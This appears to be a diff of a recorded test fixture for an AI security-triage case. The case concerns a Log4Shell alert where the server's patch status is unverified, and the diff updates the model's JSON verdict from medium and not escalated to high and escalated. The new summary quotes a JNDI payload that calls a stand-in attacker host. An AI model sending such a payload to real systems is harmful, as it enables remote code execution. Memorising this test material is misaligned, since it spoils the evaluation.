@@ -1,14 +1,14 @@
 {
   "case_id": "T5_log4shell_unverified_patch_claim",
-  "prompt_sha256": "721be1b3b05253a3fa7eee58fdd2fb01396b44ebc137cd84b61e6fa621938eb3",
+  "prompt_sha256": "25bcedd5bea60d1b39f9157eb23f17e48d1b8f1afdec77dd920b586e44260a33",
   "model": "claude-opus-5-5",
-  "response_text": "{\"severity\": \"medium\", \"confidence\": \"medium\", \"mitre_techniques\": [\"T1190\"], \"summary\": \"An external IP sent a Log4Shell-style JNDI LDAP string in the User-Agent header to an internal Java application that is patched for CVE-2021-44228, but its status for the follow-up Log4j CVEs is unconfirmed.\", \"recommended_actions\": [\"Confirm the Log4j version on the target server also covers CVE-2021-45046 and CVE-2021-45105, not just CVE-2021-44228.\", \"Search firewall and proxy logs for outbound LDAP or RMI connections from the Java application server, including any connection or DNS lookup to attacker-domain.com.\", \"Review the application host for unexpected child processes spawned by the Java service around the time of the request.\", \"Check whether the WAF blocked or only logged the request, and block the source IP and attacker-domain.com at the perimeter.\", \"Escalate to Tier 2 right away if you find outbound LDAP/RMI traffic, unexpected child processes, or an incomplete patch for the follow-up CVEs.\"], \"escalate\": false, \"reasoning\": \"A JNDI string such as jndi:ldap in logs is a documented Log4Shell indicator, and T1190 Exploit Public-Facing Application is the primary technique for CVE exploitation alerts. Because the server is patched against CVE-2021-44228, the attempt is most likely unsuccessful, which lowers severity from critical. It is not yet benign, though, since the follow-up CVEs (CVE-2021-45046, CVE-2021-45105) may still apply and the post-exploitation indicators (outbound LDAP/RMI, child processes) still need to be checked.\"}",
+  "response_text": "{\"severity\":\"high\",\"confidence\":\"high\",\"mitre_techniques\":[\"T1190\"],\"summary\":\"WAF detected an external Log4Shell exploit attempt (jndi:ldap://attacker-domain.com/exploit in the User-Agent header) against an internal Java application, and the claim that the server is patched is unverified.\",\"recommended_actions\":[\"Verify the actual Log4j version on the application server and confirm mitigation for CVE-2021-44228, CVE-2021-45046, and CVE-2021-45105\",\"Search firewall, proxy, and DNS logs for outbound LDAP/RMI or DNS lookups to attacker-domain.com from the Java application server\",\"Review the application host for unexpected child processes spawned by the Java service\",\"Block the external source IP and attacker-domain.com at the perimeter and WAF\",\"Hunt across web and WAF logs for other JNDI strings (jndi:ldap, jndi:rmi) from the same source or campaign\"],\"escalate\":true,\"reasoning\":\"The context lists JNDI strings such as jndi:ldap in logs as an indicator of exploitation of CVE-2021-44228, which it says is still actively exploited in 2024, and maps CVE exploitation to T1190. The patched status is an unverified claim, and the follow-up flaws CVE-2021-45046 and CVE-2021-45105 may still apply, so this exploit attempt warrants escalation and checks for outbound LDAP and Java child processes.\"}",
   "stop_reason": "end_turn",
   "usage": {
-    "input_tokens": 1100,
-    "output_tokens": 972
+    "input_tokens": 1315,
+    "output_tokens": 486
   },
-  "latency_seconds": 10.67,
-  "git_sha": "bb7ff7b",
-  "recorded_at": "2026-12-05T03:45:12Z"
+  "latency_seconds": 7.722,
+  "git_sha": "d87d887",
+  "recorded_at": "2026-12-05T04:01:48Z"
 }
